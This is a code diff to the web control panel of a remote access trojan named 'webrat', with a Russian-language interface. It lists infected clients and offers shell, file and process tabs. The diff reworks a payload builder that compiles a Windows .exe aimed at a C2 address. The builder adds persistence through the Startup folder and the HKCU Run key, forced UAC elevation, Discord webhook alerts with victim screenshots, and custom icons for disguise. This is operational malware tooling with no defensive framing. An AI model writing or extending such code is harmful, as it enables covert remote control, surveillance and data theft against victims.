@@ -129,7 +129,7 @@ function authPage(error) {
 function sidebar(user, active) {
   const item = (key, label, href) =>
     `<a class="nav-item${active === key ? ' active' : ''}" href="${href}">${label}</a>`;
-  return `<aside><div class="logo">webrat<span>panel v0.7</span></div><nav>
+  return `<aside><div class="logo">webrat<span>panel v0.8</span></div><nav>
 ${item('clients', 'клиенты', '/app')}
 ${item('builder', 'builder', '/app/builder')}
 ${item('settings', 'настройки', '/app/settings')}
@@ -150,6 +150,17 @@ ${item('fm', 'файлы', href + '?tab=fm')}
 ${item('proc', 'процессы', href + '?tab=proc')}
 ${item('sh', 'shell', href + '?tab=sh')}
 </nav><div class="side-foot">${esc(user.login)}<br>${esc(c.ip)}</div></aside>`;
+}
+
+function builderSidebar(user, tab) {
+  const item = (key, label, href) =>
+    `<a class="nav-item${tab === key ? ' active' : ''}" href="${href}">${label}</a>`;
+  return `<aside><div class="logo">builder<span>сборка .exe</span></div><nav>
+<a class="nav-item back" href="/app"><span class="arrow">←</span>back</a>
+${item('auto', 'автозагрузка', '/app/builder?tab=auto')}
+${item('discord', 'дискорд', '/app/builder?tab=discord')}
+${item('build', 'билд', '/app/builder?tab=build')}
+</nav><div class="side-foot">${esc(user.login)}<br>${user.premium ? 'премиум' : '—'}</div></aside>`;
 }
 
 function paywall() {
@@ -187,57 +198,94 @@ ${body}</div></main></div>${user.premium ? '' : paywall()}${user.snow !== false 
 </body></html>`;
 }
 
-function builderPage(user, host) {
-  const c2 = host;
-  return head('builder', user.accent, user.snow !== false) + `<body><div class="app">${sidebar(user, 'builder')}<main>
-<header class="top"><span class="pill">сборка .exe</span></header>
-<div class="content">
-<div class="bar"><h2>builder</h2><button class="btn pri" id="go">собрать</button></div>
-<div class="builder">
-  <div class="card">
-    <h3>параметры сборки</h3>
-    <label class="fld"><span>имя сборки</span><input id="name" type="text" value="build_001"></label>
-    <label class="fld"><span>тег / группа</span><input id="tag" type="text" value="default"></label>
-    <label class="fld"><span>c2 адрес</span><input id="c2" type="text" value="${esc(c2)}"></label>
+function builderPage(user, host, tab) {
+  const auto = `<div class="card" style="max-width:520px">
+  <h3>автозапуск</h3>
+  <label class="sw"><input type="checkbox" id="admin"><span class="sw-i"></span><span class="sw-l">права администратора</span></label>
+  <div class="out">при запуске клиент попросит UAC. отказ → окно с ошибкой «запустите от имени администратора» и выход</div>
+  <label class="sw" style="margin-top:16px"><input type="checkbox" id="startup"><span class="sw-i"></span><span class="sw-l">папка автозагрузки</span></label>
+  <div class="out">%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\webrat.cmd</div>
+  <label class="sw" style="margin-top:16px"><input type="checkbox" id="run"><span class="sw-i"></span><span class="sw-l">run</span></label>
+  <div class="out">HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run → webrat</div>
+  <div class="out" style="margin-top:16px">при обоих выключенных клиент живёт только пока запущен вручную</div>
+</div>`;
 
-    <h3 style="margin-top:20px">userinit</h3>
-    <label class="sw"><input type="checkbox" id="userinit"><span class="sw-i"></span><span class="sw-l">права админа + автозапуск в winlogon</span></label>
-    <div class="out">клиент попросит UAC (при отказе — ошибка и выход), скопируется в ProgramData\webrat и прописывается в HKLM\…\Winlogon\Userinit — старт при каждом входе в систему</div>
-
-    <h3 style="margin-top:20px">discord webhook</h3>
-    <label class="sw"><input type="checkbox" id="hook"><span class="sw-i"></span><span class="sw-l">слать уведомления</span></label>
-    <label class="fld off" id="hook-fld"><span>ссылка вебхука</span><input id="webhook" type="text" placeholder="https://discord.com/api/webhooks/…" autocomplete="off" spellcheck="false"></label>
-    <div id="hook-tg" class="off">
-      <label class="sw"><input type="checkbox" id="conn" checked><span class="sw-i"></span><span class="sw-l">connect</span></label>
-      <label class="sw"><input type="checkbox" id="newconn" checked><span class="sw-i"></span><span class="sw-l">new connect</span></label>
-    </div>
-    <div class="out" style="margin-top:12px">connect — сообщение при каждом запуске, new connect — только при первом запуске на машине</div>
-
-    <div class="out" style="margin-top:16px">go · windows/amd64 · один файл, зависимостей нет</div>
+  const discord = `<div class="card" style="max-width:520px">
+  <h3>discord webhook</h3>
+  <label class="sw"><input type="checkbox" id="hook"><span class="sw-i"></span><span class="sw-l">слать уведомления</span></label>
+  <label class="fld off" id="hook-fld"><span>ссылка вебхука</span><input id="webhook" type="text" placeholder="https://discord.com/api/webhooks/…" autocomplete="off" spellcheck="false"></label>
+  <div id="hook-tg" class="off">
+    <label class="sw"><input type="checkbox" id="conn" checked><span class="sw-i"></span><span class="sw-l">connect</span></label>
+    <label class="sw"><input type="checkbox" id="newconn" checked><span class="sw-i"></span><span class="sw-l">new connect</span></label>
+    <label class="sw"><input type="checkbox" id="shot"><span class="sw-i"></span><span class="sw-l">скриншот</span></label>
   </div>
-  <div class="card">
-    <h3>результат</h3>
-    <div class="out" id="out">статус: <b>ожидание</b><br>файл: —<br>размер: —</div>
-    <a class="btn pri wide" id="dl" style="margin-top:10px;display:none">скачать exe</a>
-  </div>
-</div></div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
+  <div class="out" style="margin-top:12px">connect — сообщение при каждом запуске, new connect — только при первом запуске на машине, скриншот — снимок экрана картинкой</div>
+</div>`;
+
+  const build = `<div class="card" style="max-width:520px">
+  <h3>сборка</h3>
+  <label class="fld"><span>имя сборки</span><input id="name" type="text" value="build_001"></label>
+  <label class="fld"><span>тег / группа</span><input id="tag" type="text" value="default"></label>
+  <label class="fld"><span>c2 адрес</span><input id="c2" type="text" value="${esc(host)}"></label>
+  <label class="sw" style="margin-top:14px"><input type="checkbox" id="ico"><span class="sw-i"></span><span class="sw-l">своя иконка (.ico)</span></label>
+  <input type="file" id="ico-file" accept=".ico" hidden>
+  <div class="out" id="ico-name">файл не выбран</div>
+  <button class="btn pri wide" id="go" style="margin-top:14px">собрать</button>
+  <div class="out" id="out" style="margin-top:12px">статус: <b>ожидание</b><br>файл: —<br>размер: —</div>
+  <a class="btn pri wide" id="dl" style="margin-top:10px;display:none">скачать exe</a>
+  <div class="out" style="margin-top:12px">go · windows/amd64 · один файл, зависимостей нет</div>
+</div>`;
+
+  const body = tab === 'discord' ? discord : tab === 'build' ? build : auto;
+
+  return head('builder', user.accent, user.snow !== false) + `<body><div class="app">${builderSidebar(user, tab)}<main>
+<header class="top"><span class="pill">сборка .exe</span><span class="pill">${tab === 'auto' ? 'автозагрузка' : tab === 'discord' ? 'дискорд' : 'билд'}</span></header>
+<div class="content"><div class="bar"><h2>builder / ${tab === 'auto' ? 'автозагрузка' : tab === 'discord' ? 'дискорд' : 'билд'}</h2></div>
+${body}</div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
 <script>
-const out = document.getElementById('out');
 const clean = (s) => String(s).replace(/[&<>"]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c]));
 
 const hook = document.getElementById('hook');
-const hookFld = document.getElementById('hook-fld');
-const hookTg = document.getElementById('hook-tg');
-
-function syncHook() {
-  const on = hook.checked;
-  hookFld.classList.toggle('off', !on);
-  hookTg.classList.toggle('off', !on);
+if (hook) {
+  const fld = document.getElementById('hook-fld');
+  const tg = document.getElementById('hook-tg');
+  const sync = () => {
+    fld.classList.toggle('off', !hook.checked);
+    tg.classList.toggle('off', !hook.checked);
+  };
+  hook.onchange = sync;
+  sync();
 }
-hook.onchange = syncHook;
-syncHook();
 
-document.getElementById('go').onclick = async () => {
+let icon = '';
+const ico = document.getElementById('ico');
+const icoFile = document.getElementById('ico-file');
+const icoName = document.getElementById('ico-name');
+if (ico) {
+  ico.onchange = () => {
+    if (ico.checked) icoFile.click();
+    else { icon = ''; icoFile.value = ''; icoName.textContent = 'файл не выбран'; }
+  };
+  icoFile.onchange = () => {
+    const f = icoFile.files[0];
+    if (!f) { ico.checked = false; return; }
+    if (!/\\.ico$/i.test(f.name)) {
+      ico.checked = false;
+      icoName.textContent = 'нужен файл .ico';
+      return;
+    }
+    const r = new FileReader();
+    r.onload = () => {
+      icon = String(r.result).split(',')[1] || '';
+      icoName.textContent = f.name + ' · ' + Math.round(f.size / 1024) + ' кб';
+    };
+    r.readAsDataURL(f);
+  };
+}
+
+const go = document.getElementById('go');
+if (go) go.onclick = async () => {
+  const out = document.getElementById('out');
   out.innerHTML = 'статус: <b>компиляция…</b><br>это занимает до минуты';
   const r = await fetch('/api/build', {
     method: 'POST',
@@ -246,11 +294,15 @@ document.getElementById('go').onclick = async () => {
       name: document.getElementById('name').value,
       tag: document.getElementById('tag').value,
       c2: document.getElementById('c2').value,
-      userinit: document.getElementById('userinit').checked,
+      admin: document.getElementById('admin').checked,
+      startup: document.getElementById('startup').checked,
+      run: document.getElementById('run').checked,
       hook: hook.checked,
       webhook: document.getElementById('webhook').value,
       conn: document.getElementById('conn').checked,
-      newconn: document.getElementById('newconn').checked
+      newconn: document.getElementById('newconn').checked,
+      shot: document.getElementById('shot').checked,
+      icon
     })
   });
   const j = await r.json().catch(() => ({}));
